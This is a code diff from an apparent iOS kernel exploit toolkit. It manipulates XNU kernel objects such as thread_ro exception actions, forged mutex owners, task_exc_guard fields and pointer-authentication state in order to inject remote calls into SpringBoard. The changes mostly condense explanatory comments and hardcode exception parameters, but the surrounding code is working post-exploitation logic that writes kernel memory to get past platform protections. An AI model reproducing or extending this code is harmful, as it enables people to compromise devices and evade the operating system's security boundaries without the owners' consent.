@@ -74,18 +74,8 @@ static BOOL gRCDuoWorkerIOQuarantined;
 static void RCLog(krw_log_block_t logger, NSString* format, ...);
 static NSError* RCError(NSInteger code, NSString* message);
 
-/*
- * The forged mutex owner must also be the thread that performs the real
- * lock/unlock wake. lck_mtx_lock_slow only carries the waiter
- * bit into the acquired lock when the current thread matches the turnstile
- * inheritor.  A different caller can therefore clear an ownerless lock
- * without waking the parked TRO helper.
- *
- * Keep this thread entirely in userspace between publishing its port and the
- * controller's wake command.  In particular, the controller thread remains
- * free to block receiving the autonomous worker result without creating the
- * run-64 turnstile cycle.
- */
+// The forged mutex owner must perform the real wake. It stays in userspace
+// until commanded, while the controller waits for the autonomous worker.
 typedef struct {
     _Atomic int phase;
     _Atomic uint32_t threadPort;
@@ -216,14 +206,8 @@ static BOOL RCReadPointer(uint64_t address, uint64_t* value, NSError** error, NS
     return YES;
 }
 
-/*
- * thread_ro points at an allocated array of exception_action objects. XNU
- * keeps that array for the thread's lifetime, even after a null-port update.
- * Each selected mask bit chooses one entry. The exact kernel resolver supplies
- * the entry size in bytes, and the first 8-byte field is the signed port
- * pointer. A cleared entry has a raw zero port. Preserve a 42-bit allocation
- * tag on the array address when the socket worker reads those fields.
- */
+// Each selected mask indexes an exception_action entry whose first eight bytes
+// hold the signed port pointer. Preserve the array's 42-bit allocation tag.
 static BOOL RCExceptionActionPortsAreClear(uint64_t rawActions, exception_mask_t masks, uint32_t actionSize, BOOL* portsClear, NSError** error, NSString* label) {
     if (!portsClear) {
         if (error) *error = RCError(170, @"missing exception-action state output");
@@ -353,19 +337,8 @@ static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread, RCDu
     return YES;
 }
 
-/*
- * exception_deliver() marks the target TH_IN_MACH_EXCEPTION before invoking a
- * state-style handler. thread_set_state_allowed() applies the
- * cross-process entitlement policy only while that bit is set.  Clearing it
- * immediately before the reply takes the normal no-entitlement exception
- * return path, where XNU authenticates the supplied user pointers and signs
- * the resulting arm_saved_state itself.  exception_deliver() clears the same
- * bit again after the reply, so restoring the pre-exception options qword is
- * also the kernel's eventual steady state.
- *
- * Keep the write last, drain the carrier, and reply immediately. No target
- * state read is needed here.
- */
+// Clear TH_IN_MACH_EXCEPTION immediately before replying. XNU then validates
+// and signs the user state on the normal exception-return path.
 static BOOL RCPrepareCrossProcessExceptionReply(uint64_t kernelThread, uint64_t originalOptions, NSString* phase, NSError** error) {
     const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
     if (originalOptions & RCThreadInMachException) {
@@ -379,14 +352,9 @@ static BOOL RCPrepareCrossProcessExceptionReply(uint64_t kernelThread, uint64_t 
     return YES;
 }
 
-/*
- * Kolbicz Cyanide's TRO dance.
- * XNU signs the exception-action pointer for the real thread; we never copy
- * the PAC-bound pointer between thread_ro allocations.
- */
+// XNU installs and signs the action for the target thread_ro allocation.
 static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro, mach_port_t dummyThreadMach, uint64_t dummyThread, uint64_t dummyTro, exception_mask_t masks,
-                                           mach_port_t exceptionPort, exception_behavior_t behavior, thread_state_flavor_t flavor, const RCDuoTROPostWakePlan* postWake, BOOL* actionsMayBeInstalled,
-                                           BOOL* dummyMutexSafe, BOOL* helperReleased, krw_log_block_t logger, NSError** error) {
+                                           mach_port_t exceptionPort, const RCDuoTROPostWakePlan* postWake, BOOL* actionsMayBeInstalled, BOOL* dummyMutexSafe, krw_log_block_t logger, NSError** error) {
     const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
     pthread_t helperPthread = NULL;
     mach_port_t helperMach = MACH_PORT_NULL;
@@ -402,7 +370,6 @@ static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro
 
     if (actionsMayBeInstalled) *actionsMayBeInstalled = NO;
     if (dummyMutexSafe) *dummyMutexSafe = YES;
-    if (helperReleased) *helperReleased = NO;
 
     void* setPorts = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
     if (!setPorts) {
@@ -430,10 +397,7 @@ static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro
         if (error) *error = RCError(49, [NSString stringWithFormat:@"TRO helper thread_get_state failed: 0x%x", kr]);
         goto cleanup;
     }
-    // arm_thread_state64_set_*_fptr applies the state flag's user
-    // diversifier and authenticates the source function pointer before
-    // resigning it for the thread state. The old hand-built modifier did
-    // neither: run 46 died at the helper PC with CODESIGNING Invalid Page.
+    // These helpers authenticate and resign PC/LR for this suspended thread.
     _Static_assert(sizeof(arm_thread_state64_t) == sizeof(RCDuoThreadState), "unexpected public thread-state layout");
     arm_thread_state64_t signedState = {0};
     memcpy(&signedState, &state, sizeof(state));
@@ -443,8 +407,8 @@ static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro
     state.x[0] = dummyThreadMach;
     state.x[1] = masks;
     state.x[2] = exceptionPort;
-    state.x[3] = behavior;
-    state.x[4] = flavor;
+    state.x[3] = EXCEPTION_STATE | MACH_EXCEPTION_CODES;
+    state.x[4] = ARM_THREAD_STATE64;
     if (!RCSetThreadState(helperMach, helperThread, &state, error)) {
         goto cleanup;
     }
@@ -482,15 +446,10 @@ static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro
         if (error) *error = RCError(49, [NSString stringWithFormat:@"dummy TRO mutex was not initially clear: 0x%016llx", dummyMutex]);
         goto cleanup;
     }
-    // Once the owner field may have changed, no Mach operation may target the
-    // dummy until the ownerless handoff has been proved by readback. The
-    // dedicated wake owner remains in a syscall-free user loop while the
-    // controller receives the worker completion, then that same owner issues
-    // the real lock/unlock wake. Run 64 proved that the receiving controller
-    // thread itself cannot safely be the forged owner.
+    // Do not target the dummy after changing its owner until the worker proves
+    // the ownerless handoff. The dedicated owner performs the later wake.
     if (dummyMutexSafe) *dummyMutexSafe = NO;
-    // The controller cannot issue socket requests while its helper owns this
-    // lock. The autonomous worker performs every dependent read and write.
+    // The worker performs dependent kernel I/O while the controller cannot.
     RCDuoTROPlan plan = {
         .helperThread = helperThread,
         .dummyThread = dummyThread,
@@ -499,8 +458,8 @@ static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro
         .masks = masks,
         .dummyMutex = dummyThread + o->thread_mutex_lck_mtx_data,
         .ownerCtid = ownerCtid,
-        .behavior = behavior,
-        .flavor = flavor,
+        .behavior = EXCEPTION_STATE | MACH_EXCEPTION_CODES,
+        .flavor = ARM_THREAD_STATE64,
     };
     if (postWake) plan.postWake = *postWake;
     if (!RCDuoWorkerIOTROBegin(&gRCDuoWorkerIO, &plan, error)) goto cleanup;
@@ -517,10 +476,7 @@ static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro
     if (!ownerless || !quiesced) goto cleanup;
     if (dummyMutexSafe) *dummyMutexSafe = YES;
     if (actionsMayBeInstalled) *actionsMayBeInstalled = (workerResult.flags & RCDuoTROResultRetargetAttempted) != 0;
-    // Waking the dummy also releases a helper whose stack signature did
-    // not match. Its exception action then stays on the owned dummy. The
-    // dedicated thread must perform this operation because it is also the
-    // forged owner recorded as the turnstile inheritor.
+    // The forged owner must also wake a helper whose stack proof failed.
     if (!RCDuoIssueMutexWake(wakeContext, &wakeThreadReleased, error)) {
         if (dummyMutexSafe) *dummyMutexSafe = NO;
         goto cleanup;
@@ -537,14 +493,13 @@ static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro
          * AST until the helper's real return trampoline reports success. */
         if (waitTicks != 0 && (waitTicks % 100) == 0 && wakeRetries < 3) {
             ++wakeRetries;
-            kern_return_t retryKR = thread_set_exception_ports(dummyThreadMach, 0, exceptionPort, behavior, flavor);
+            kern_return_t retryKR = thread_set_exception_ports(dummyThreadMach, 0, exceptionPort, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
             if (retryKR != KERN_SUCCESS) break;
         }
         usleep(10000);
     }
     int helperResult = atomic_load_explicit(&gRCDuoHelperResult, memory_order_relaxed);
     BOOL helperExited = atomic_load_explicit(&gRCDuoHelperExited, memory_order_acquire);
-    if (helperReleased) *helperReleased = helperExited;
     if (!helperExited || helperResult != KERN_SUCCESS) {
         if (error)
             *error = RCError(54, [NSString stringWithFormat:@"queued TRO helper failed to return: "
@@ -774,9 +729,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         return NO;
     }
     KRWInfo info = krw_info();
-    // The controller and worker must use the same boot addresses. Require the
-    // authenticated live worker here so each read, write, and quiesce in this
-    // call reaches the worker session selected during its initialization.
+    // Require the live worker created for this KRW session.
     if (!gRCDuoWorkerIO.state || gRCDuoWorkerIO.pendingScript) {
         if (error) *error = RCError(68, @"RemoteCall requires an authenticated worker I/O session on this boot");
         return NO;
@@ -863,10 +816,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         goto cleanup;
     }
 
-    // Snapshot and validate every value needed to arm the guard before the
-    // TRO handoff.  After the helper returns, the slow carrier performs only
-    // writes to the task/thread objects and never dereferences the captured
-    // threads_ro allocation until the target is parked on our exception port.
+    // Snapshot all guard fields before the handoff can replace thread_ro.
     guardWordAddress = targetTask + (o->task_exc_guard & ~7U);
     machInfoAddress = targetThread + o->thread_mach_exc_os_reason;
     codeAddress = targetThread + o->thread_mach_exc_code;
@@ -928,10 +878,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     if (!RCDuoEnableNoPtrauthThreadState(targetThread, targetOriginalMachineFlagsWord, &operationError)) goto cleanup;
     targetNoPtrauthEnabled = YES;
 
-    // Cyanide clears MP_FATAL/MP_CORPSE before it arms any thread, so this is
-    // intentionally an exact (potentially decreasing) update. Preserve the
-    // neighboring task field and mutate SpringBoard only after address
-    // translation, the dummy thread, and the exception port are ready.
+    // Preserve the neighboring task field while enabling nonfatal delivery.
     guardPatched = YES;
     if (!RCWrite64(guardWordAddress, deliverGuardWord, &operationError, @"task_exc_guard delivery")) goto cleanup;
     uint64_t guardReadback = 0;
@@ -940,9 +887,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         goto cleanup;
     }
 
-    // Prepare and verify every target-thread field before the TRO swap.  Once
-    // exception actions are installed the old threads_ro allocation may be
-    // retired, so no slow read is allowed between helper completion and AST.
+    // Verify target fields before thread_ro can be replaced.
     if (!RCWrite64(machInfoAddress, machInfo, &operationError, @"thread mach_exc guard type")) goto cleanup;
     guardFieldsPatched = YES;
     if (!RCWrite64(codeAddress, guardCode, &operationError, @"thread mach_exc guard code")) goto cleanup;
@@ -955,8 +900,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         goto cleanup;
     }
 
-    // In particular, drain the model that read targetTro+exc_actions before
-    // thread_set_exception_ports can retire that threads_ro allocation.
+    // Drain the last thread_ro read before XNU can retire that allocation.
     if (!RCQuiesceTransport(180000, &operationError, @"pre-tro")) {
         goto cleanup;
     }
@@ -967,12 +911,10 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         .restoreAddress = {machInfoAddress, codeAddress},
         .restoreValue = {originalMachInfo, originalCode},
     };
-    if (!RCSetExceptionPortWithTRODance(selfTask, targetTro, dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64, &postWake,
-                                        &actionsMayBeInstalled, &dummyMutexSafe, NULL, logger, &operationError))
+    if (!RCSetExceptionPortWithTRODance(selfTask, targetTro, dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort, &postWake, &actionsMayBeInstalled, &dummyMutexSafe, logger, &operationError))
         goto cleanup;
     actionsMayBeInstalled = YES;
-    // The worker issues AST_GUARD only after the exception action is live;
-    // the validated exception message is the authoritative completion proof.
+    // The worker arms AST_GUARD only after the action is live.
     injectionPatched = YES;
     RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued", RCASTGuard, guardCode);
 
@@ -1028,9 +970,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     }
     RCLog(logger, @"RC DUO RESTORE verified=1 repeat_exception=0");
 
-    // All objects targeted by delayed models (dummy and PAC helpers included)
-    // remain alive until this drain completes.  SpringBoard is already running
-    // again, so an unload backlog cannot strand its oldest thread.
+    // Keep helper objects alive until every delayed model unload completes.
     if (!RCQuiesceTransport(180000, &operationError, @"post-target-resume")) goto cleanup;
     postTargetQuiesced = YES;
 
@@ -1040,11 +980,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         goto cleanup;
     }
 
-    // thread_set_exception_ports replaced the target's thread_ro object when
-    // it installed our action. Resolve the live replacement and run the same
-    // kernel API again with a null port. This lets XNU retire the action with
-    // its correct ownership and PAC state. Directly writing the captured old
-    // thread_ro pointer would access freed memory.
+    // Resolve the replacement thread_ro, then let XNU clear its signed action.
     {
         uint64_t liveTargetTro = 0, liveDummyTro = 0;
         uint64_t liveOwner = 0, liveProc = 0, liveTask = 0;
@@ -1063,8 +999,8 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         if (liveActions != 0) {
             BOOL clearMayHaveChangedActions = NO;
             BOOL clearDummyMutexSafe = YES;
-            if (!RCSetExceptionPortWithTRODance(selfTask, liveTargetTro, dummyThreadMach, dummyThread, liveDummyTro, masks, MACH_PORT_NULL, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64,
-                                                NULL, &clearMayHaveChangedActions, &clearDummyMutexSafe, NULL, logger, &operationError)) {
+            if (!RCSetExceptionPortWithTRODance(selfTask, liveTargetTro, dummyThreadMach, dummyThread, liveDummyTro, masks, MACH_PORT_NULL, NULL, &clearMayHaveChangedActions,
+                                                &clearDummyMutexSafe, logger, &operationError)) {
                 if (!clearDummyMutexSafe) dummyMutexSafe = NO;
                 goto cleanup;
             }
@@ -1121,9 +1057,7 @@ cleanup:
         }
     }
     targetParked = pendingActive;
-    // Once AST has been issued, an absent trap is not recoverable through the
-    // slow carrier: the target may consume the bit while a read is in flight.
-    // If a trap did arrive, the kernel-provided state below is the recovery.
+    // After AST issue, only a received exception provides a safe recovery state.
     if (injectionPatched && !targetParked) {
         gRCDuoWorkerIOQuarantined = YES;
         RCLog(logger, @"RC DUO CLEANUP target_quarantined=1 reason=not-parked ast_armed=1 reboot_required=1");
@@ -1143,9 +1077,7 @@ cleanup:
         }
     }
 
-    // A failed null-port rotation can leave the target referring to our port.
-    // Keep this process, port, worker, and socket alive. Exiting would turn the
-    // target action into a dead port while SpringBoard still owns it.
+    // Retain the process and port if SpringBoard may still reference the action.
     if (actionsMayBeInstalled) {
         gRCDuoWorkerIOQuarantined = YES;
         RCLog(logger, @"RC DUO CLEANUP target_handler_retained=1 reason=threads-ro-rotated reboot_required=1");
